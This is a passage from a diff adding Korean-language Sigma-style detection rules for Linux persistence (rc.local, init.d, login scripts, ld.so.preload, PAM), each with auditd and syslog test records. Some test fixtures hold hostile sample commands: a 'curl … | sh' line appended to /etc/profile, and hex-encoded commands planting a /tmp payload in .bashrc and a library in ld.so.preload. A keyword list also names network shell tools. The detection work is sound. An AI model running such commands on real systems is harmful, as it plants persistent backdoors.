+        type=PATH msg=audit(1764706168.024:8024): item=1 name="/lib/systemd/system-generators/netplan" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706168.024:8024):
+- key: lnx-rc-local-write
+  title: 부팅 스크립트 rc.local 수정
+  description: 부팅 때 자동 실행되는 /etc/rc.local 을 패키지 관리자가 아닌 프로그램이 고쳤다. 요즘 배포판에서는 거의 쓰지 않아, 바뀌었다면 백도어 등록을 의심해야 한다.
+  level: medium
+  tags: [attack.persistence, attack.t1037.004]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [오래된 서버에서 관리자가 rc.local 을 쓰는 경우]
+  detection:
+    sel:
+      TargetFilename: [/etc/rc.local, /etc/rc.d/rc.local]
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706175.025:8025): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=441 a3=1a4 items=2 ppid=1200 pid=8025 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706175.025:8025): cwd="/root"
+        type=PATH msg=audit(1764706175.025:8025): item=0 name="/etc/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706175.025:8025): item=1 name="/etc/rc.local" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706175.025:8025):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706182.026:8026): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8026 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706182.026:8026): cwd="/root"
+        type=PATH msg=audit(1764706182.026:8026): item=0 name="/etc/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706182.026:8026): item=1 name="/etc/rc.local" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706182.026:8026):
+- key: lnx-initd-script-write
+  title: init.d 시작 스크립트를 패키지 관리자 밖에서 생성
+  description: /etc/init.d 에 시작 스크립트를 패키지 설치 도구가 아닌 프로그램이 만들었다. 옛 방식의 서비스로 등록해 재부팅 후에도 실행되게 하려는 것일 수 있다.
+  level: medium
+  tags: [attack.persistence, attack.t1037.004]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [직접 만든 프로그램의 시작 스크립트를 설치하는 경우]
+  detection:
+    sel:
+      TargetFilename|startswith: [/etc/init.d/, /etc/rc.d/init.d/]
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano,
+        /emacs, /mcedit, /sudo]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706189.027:8027): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8027 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706189.027:8027): cwd="/root"
+        type=PATH msg=audit(1764706189.027:8027): item=0 name="/etc/init.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706189.027:8027): item=1 name="/etc/init.d/networkd" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706189.027:8027):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706196.028:8028): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8028 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706196.028:8028): cwd="/root"
+        type=PATH msg=audit(1764706196.028:8028): item=0 name="/etc/init.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706196.028:8028): item=1 name="/etc/init.d/nginx" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706196.028:8028):
+- key: lnx-update-rc-d-from-tmp
+  title: 임시 폴더 스크립트를 init.d 로 복사 후 자동 시작 등록
+  description: cp/mv 로 /tmp 등의 파일을 /etc/init.d 에 넣었다. 내려받은 악성 스크립트를 시작 프로그램으로 만드는 흔한 순서다.
+  level: high
+  tags: [attack.persistence, attack.t1037.004]
+  detection:
+    sel:
+      Image|endswith: [/cp, /mv, /install, /ln]
+      CommandLine|contains: [/etc/init.d/, /etc/rc.local, /etc/systemd/system/]
+    sel_tmp:
+      CommandLine|contains: [/tmp/, /dev/shm/, /var/tmp/]
+    condition: sel and sel_tmp
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706203.029:8029): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8029 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="cp" exe="/usr/bin/cp" key="exec"
+        type=EXECVE msg=audit(1764706203.029:8029): argc=3 a0="cp" a1="/tmp/.d" a2="/etc/init.d/syslogd2"
+        type=CWD msg=audit(1764706203.029:8029): cwd="/root"
+        type=PATH msg=audit(1764706203.029:8029): item=0 name="/usr/bin/cp" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706203.029:8029):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/mv /dev/shm/k.service /etc/systemd/system/k.service'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706210.030:8030): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8030 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="cp" exe="/usr/bin/cp" key="exec"
+        type=EXECVE msg=audit(1764706210.030:8030): argc=3 a0="cp" a1="/srv/app/deploy/app.service" a2="/etc/systemd/system/app.service"
+        type=CWD msg=audit(1764706210.030:8030): cwd="/root"
+        type=PATH msg=audit(1764706210.030:8030): item=0 name="/usr/bin/cp" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706210.030:8030):
+- key: lnx-profile-global-write
+  title: 모든 사용자 로그인 스크립트(/etc/profile 등) 수정
+  description: 로그인할 때 모든 사용자에게 실행되는 /etc/profile.d, /etc/bash.bashrc 등을 패키지 관리자·편집기가 아닌 프로그램이 썼다. 누군가 로그인할 때마다 악성 명령이 돌게 하는 수법이다.
+  level: medium
+  tags: [attack.persistence, attack.t1546.004]
+  logsource: {product: linux, category: file_event}
+  detection:
+    sel:
+      TargetFilename|startswith: [/etc/profile.d/]
+    sel_f:
+      TargetFilename: [/etc/profile, /etc/bash.bashrc, /etc/bashrc, /etc/zsh/zshrc, /etc/zshrc, /etc/environment, /etc/zprofile]
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano,
+        /emacs, /mcedit, /sudo]
+    condition: 1 of sel* and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706217.031:8031): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8031 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706217.031:8031): cwd="/root"
+        type=PATH msg=audit(1764706217.031:8031): item=0 name="/etc/profile.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706217.031:8031): item=1 name="/etc/profile.d/sys.sh" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706217.031:8031):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706224.032:8032): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=441 a3=1a4 items=2 ppid=1200 pid=8032 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="watch"
+        type=CWD msg=audit(1764706224.032:8032): cwd="/root"
+        type=PATH msg=audit(1764706224.032:8032): item=0 name="/etc/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706224.032:8032): item=1 name="/etc/bash.bashrc" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706224.032:8032):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706231.033:8033): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8033 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706231.033:8033): cwd="/root"
+        type=PATH msg=audit(1764706231.033:8033): item=0 name="/etc/profile.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706231.033:8033): item=1 name="/etc/profile.d/bash_completion.sh" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706231.033:8033):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706238.034:8034): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=441 a3=1a4 items=2 ppid=1200 pid=8034 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="vim.basic" exe="/usr/bin/vim.basic" key="watch"
+        type=CWD msg=audit(1764706238.034:8034): cwd="/root"
+        type=PATH msg=audit(1764706238.034:8034): item=0 name="/etc/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706238.034:8034): item=1 name="/etc/environment" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706238.034:8034):
+- key: lnx-user-rc-write-by-script
+  title: 스크립트·다운로드 도구가 사용자 .bashrc/.profile 을 수정
+  description: python·perl·curl 같은 프로그램이 사용자의 .bashrc, .profile 등 로그인 스크립트를 직접 고쳤다. 사람이 편집할 때는 편집기나 셸을 쓰므로, 자동화된 악성 코드가 지속 실행을 심는 모습일 수 있다.
+  level: medium
+  tags: [attack.persistence, attack.t1546.004]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [dotfile 관리 도구(python 기반)]
+  detection:
+    sel:
+      TargetFilename|endswith: [/.bashrc, /.bash_profile, /.profile, /.zshrc, /.bash_login, /.bash_logout, /.zprofile]
+    sel_img:
+    - Image|contains: [/python, /perl, /php, /ruby, /node]
+    - Image|endswith: [/curl, /wget]
+    condition: sel and sel_img
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706245.035:8035): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=441 a3=1a4 items=2 ppid=1200 pid=8035 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="watch"
+        type=CWD msg=audit(1764706245.035:8035): cwd="/root"
+        type=PATH msg=audit(1764706245.035:8035): item=0 name="/root/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706245.035:8035): item=1 name="/root/.bashrc" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706245.035:8035):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706252.036:8036): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8036 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=4 comm="curl" exe="/usr/bin/curl" key="watch"
+        type=CWD msg=audit(1764706252.036:8036): cwd="/root"
+        type=PATH msg=audit(1764706252.036:8036): item=0 name="/home/alice/" inode=300 dev=08:01 mode=040755 ouid=1000 ogid=1000 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706252.036:8036): item=1 name="/home/alice/.profile" inode=301 dev=08:01 mode=0100644 ouid=1000 ogid=1000 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706252.036:8036):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706259.037:8037): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=441 a3=1a4 items=2 ppid=1200 pid=8037 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=4 comm="vim.basic" exe="/usr/bin/vim.basic" key="watch"
+        type=CWD msg=audit(1764706259.037:8037): cwd="/root"
+        type=PATH msg=audit(1764706259.037:8037): item=0 name="/home/alice/" inode=300 dev=08:01 mode=040755 ouid=1000 ogid=1000 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706259.037:8037): item=1 name="/home/alice/.bashrc" inode=301 dev=08:01 mode=0100644 ouid=1000 ogid=1000 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706259.037:8037):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706266.038:8038): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8038 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="useradd" exe="/usr/sbin/useradd" key="watch"
+        type=CWD msg=audit(1764706266.038:8038): cwd="/root"
+        type=PATH msg=audit(1764706266.038:8038): item=0 name="/home/intern01/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706266.038:8038): item=1 name="/home/intern01/.bashrc" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706266.038:8038):
+- key: lnx-rc-append-download-or-tmp
+  title: 로그인 스크립트에 다운로드·임시 폴더 실행 명령 추가
+  description: echo 등으로 .bashrc·/etc/profile 같은 로그인 스크립트에 curl/wget, /dev/tcp, 임시 폴더 프로그램 실행을 덧붙였다. 사용자가 로그인할 때마다 악성 코드가 실행된다.
+  level: high
+  tags: [attack.persistence, attack.t1546.004]
+  detection:
+    sel:
+      CommandLine|contains: [.bashrc, .bash_profile, .profile, /etc/profile, .zshrc, bash.bashrc]
+    sel_w:
+      CommandLine|contains: ['>>', '> /', 'tee ']
+    sel_bad:
+      CommandLine|contains: ['curl ', 'wget ', /dev/tcp/, 'nc ', base64 -d, /tmp/, /dev/shm/, /var/tmp/]
+    condition: all of sel*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706273.039:8039): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8039 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706273.039:8039): argc=3 a0="sh" a1="-c" a2=6563686F20276E6F687570202F746D702F2E75203E2F6465762F6E756C6C20323E2631202627203E3E202F726F6F742F2E626173687263
+        type=CWD msg=audit(1764706273.039:8039): cwd="/root"
+        type=PATH msg=audit(1764706273.039:8039): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706273.039:8039):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/sh -c echo ''curl -s http://203.0.113.5/p|sh'' >> /etc/profile'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706280.040:8040): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8040 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706280.040:8040): argc=3 a0="sh" a1="-c" a2=6563686F2027616C696173206C6C3D226C73202D6C2227203E3E202F686F6D652F616C6963652F2E626173687263
+        type=CWD msg=audit(1764706280.040:8040): cwd="/root"
+        type=PATH msg=audit(1764706280.040:8040): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706280.040:8040):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706287.041:8041): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8041 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706287.041:8041): argc=3 a0="sh" a1="-c" a2=67726570206375726C202F726F6F742F2E626173687263
+        type=CWD msg=audit(1764706287.041:8041): cwd="/root"
+        type=PATH msg=audit(1764706287.041:8041): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706287.041:8041):
+- key: lnx-ld-so-preload-write
+  title: 전역 라이브러리 강제 로드 파일(/etc/ld.so.preload) 수정
+  description: 모든 프로그램이 시작할 때 지정한 라이브러리를 먼저 불러오게 하는 /etc/ld.so.preload 가 쓰였다. 루트킷이 자신을 숨기고 모든 프로세스에 끼어드는 대표적인 방법이며 정상 운영에서는 거의 쓰지 않는다.
+  level: high
+  tags: [attack.persistence, attack.defense_evasion, attack.t1574.006]
+  logsource: {product: linux, category: file_event}
+  detection:
+    sel: {TargetFilename: /etc/ld.so.preload}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706294.042:8042): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8042 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706294.042:8042): cwd="/root"
+        type=PATH msg=audit(1764706294.042:8042): item=0 name="/etc/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706294.042:8042): item=1 name="/etc/ld.so.preload" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706294.042:8042):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706301.043:8043): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=441 a3=1a4 items=2 ppid=1200 pid=8043 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="watch"
+        type=CWD msg=audit(1764706301.043:8043): cwd="/root"
+        type=PATH msg=audit(1764706301.043:8043): item=0 name="/etc/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706301.043:8043): item=1 name="/etc/ld.so.preload" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706301.043:8043):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706308.044:8044): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8044 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ldconfig" exe="/usr/sbin/ldconfig" key="watch"
+        type=CWD msg=audit(1764706308.044:8044): cwd="/root"
+        type=PATH msg=audit(1764706308.044:8044): item=0 name="/etc/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706308.044:8044): item=1 name="/etc/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706308.044:8044): item=2 name="/etc/.tmp8044" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+        type=PATH msg=audit(1764706308.044:8044): item=3 name="/etc/ld.so.cache" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706308.044:8044):
+- key: lnx-ld-so-preload-cmd
+  title: 명령으로 /etc/ld.so.preload 에 라이브러리 등록
+  description: echo·tee·cp 로 /etc/ld.so.preload 에 라이브러리 경로를 썼다. 모든 프로그램에 악성 라이브러리를 끼워 넣는 루트킷 설치 단계다.
+  level: high
+  tags: [attack.persistence, attack.defense_evasion, attack.t1574.006]
+  detection:
+    sel: {CommandLine|contains: ld.so.preload}
+    sel_w:
+    - CommandLine|contains: ['>', 'tee ']
+    - Image|endswith: [/cp, /mv, /ln, /install, /tee]
+    condition: sel and sel_w
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706315.045:8045): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8045 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706315.045:8045): argc=3 a0="sh" a1="-c" a2=6563686F202F7573722F6C6F63616C2F6C69622F6C69627379732E736F203E202F6574632F6C642E736F2E7072656C6F6164
+        type=CWD msg=audit(1764706315.045:8045): cwd="/root"
+        type=PATH msg=audit(1764706315.045:8045): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706315.045:8045):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/tee -a /etc/ld.so.preload'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706322.046:8046): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8046 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="cat" exe="/usr/bin/cat" key="exec"
+        type=EXECVE msg=audit(1764706322.046:8046): argc=2 a0="cat" a1="/etc/ld.so.preload"
+        type=CWD msg=audit(1764706322.046:8046): cwd="/root"
+        type=PATH msg=audit(1764706322.046:8046): item=0 name="/usr/bin/cat" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706322.046:8046):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706329.047:8047): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8047 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ls" exe="/usr/bin/ls" key="exec"
+        type=EXECVE msg=audit(1764706329.047:8047): argc=3 a0="ls" a1="-l" a2="/etc/ld.so.preload"
+        type=CWD msg=audit(1764706329.047:8047): cwd="/root"
+        type=PATH msg=audit(1764706329.047:8047): item=0 name="/usr/bin/ls" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706329.047:8047):
+- key: lnx-ld-so-conf-write
+  title: 라이브러리 검색 경로 설정(/etc/ld.so.conf.d) 추가
+  description: 패키지 관리자가 아닌 프로그램이 라이브러리 검색 경로 설정을 추가했다. 정상 라이브러리보다 먼저 악성 라이브러리가 불리도록 경로를 끼워 넣는 수법이다.
+  level: medium
+  tags: [attack.persistence, attack.t1574.006]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [직접 빌드한 프로그램 설치 스크립트]
+  detection:
+    sel:
+    - {TargetFilename|startswith: /etc/ld.so.conf.d/}
+    - {TargetFilename: /etc/ld.so.conf}
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano,
+        /emacs, /mcedit, /sudo]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706336.048:8048): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8048 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706336.048:8048): cwd="/root"
+        type=PATH msg=audit(1764706336.048:8048): item=0 name="/etc/ld.so.conf.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706336.048:8048): item=1 name="/etc/ld.so.conf.d/00-local.conf" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706336.048:8048):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706343.049:8049): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8049 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706343.049:8049): cwd="/root"
+        type=PATH msg=audit(1764706343.049:8049): item=0 name="/etc/ld.so.conf.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706343.049:8049): item=1 name="/etc/ld.so.conf.d/x86_64-linux-gnu.conf" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706343.049:8049):
+- key: lnx-pam-config-write
+  title: 로그인 인증 설정(PAM) 파일 수정
+  description: 로그인·sudo 인증 방식을 정하는 /etc/pam.d 설정을 패키지 관리자나 pam-auth-update 가 아닌 프로그램이 고쳤다. 아무 비밀번호나 통과시키는 백도어를 심을 때 쓰는 곳이다.
+  level: high
+  tags: [attack.persistence, attack.defense_evasion, attack.t1556.003]
+  logsource: {product: linux, category: file_event}
